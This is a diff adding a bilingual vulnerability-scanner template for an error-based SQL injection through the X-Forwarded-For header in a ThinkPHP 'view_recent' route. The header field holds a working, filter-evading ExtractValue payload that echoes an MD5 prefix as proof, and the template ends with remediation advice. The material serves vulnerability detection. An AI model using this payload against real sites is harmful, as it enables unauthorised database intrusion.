@@ -1,0 +1,63 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-view-recent-xff-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /index.php?s=/home/article/view_recent/name/1
+    Headers: 'X-Forwarded-For: 1'')And/**/ExtractValue(1,ConCat(0x5c,(sElEct/**/Md5(2333))))#'
+    PostData: ''
+    AdditionalParams: ''
+    Remark: X-Forwarded-For 头注入 extractvalue 报错回显 md5(2333) 前缀
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f7e0b956540676a1
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 88
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - sqli
+  - thinkphp
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP view_recent X-Forwarded-For 报错注入（MD5 前缀回显）
+    Description: |
+      ThinkPHP 部分业务模块把 X-Forwarded-For 头拼入 SQL（用于"最近浏览"记录），造成报错注入。
+      判定依据（**强特征回显**）：extractvalue 回显 md5(2333) 的前 16 位
+      f7e0b956540676a1（extractvalue 输出截断到 32 字符，取前缀稳定命中）。
+      已知边界：仅影响带 view_recent 路由且记录 XFF 的站点；头被清洗时不命中（漏报非误报）。
+    Solution: |
+      对 HTTP 头入库前做参数化处理/类型校验；升级 ThinkPHP 修复版本。
+  en:
+    Name: ThinkPHP view_recent X-Forwarded-For Error-based SQL Injection (MD5 Prefix Echo)
+    Description: |
+      Some ThinkPHP application modules concatenate the X-Forwarded-For header into SQL
+      (for "recently viewed" tracking), causing error-based injection.
+      Detection (strong evidence): extractvalue echoes the first 16 chars of md5(2333)
+      f7e0b956540676a1 (extractvalue truncates output to 32 chars; the prefix matches
+      reliably).
+      Known limits: only affects sites exposing the view_recent route that store XFF;
+      sanitized headers cause a miss (false negative, not false positive).
+    Solution: |
+      Parameterize/validate HTTP headers before storing; upgrade ThinkPHP to the patched version.
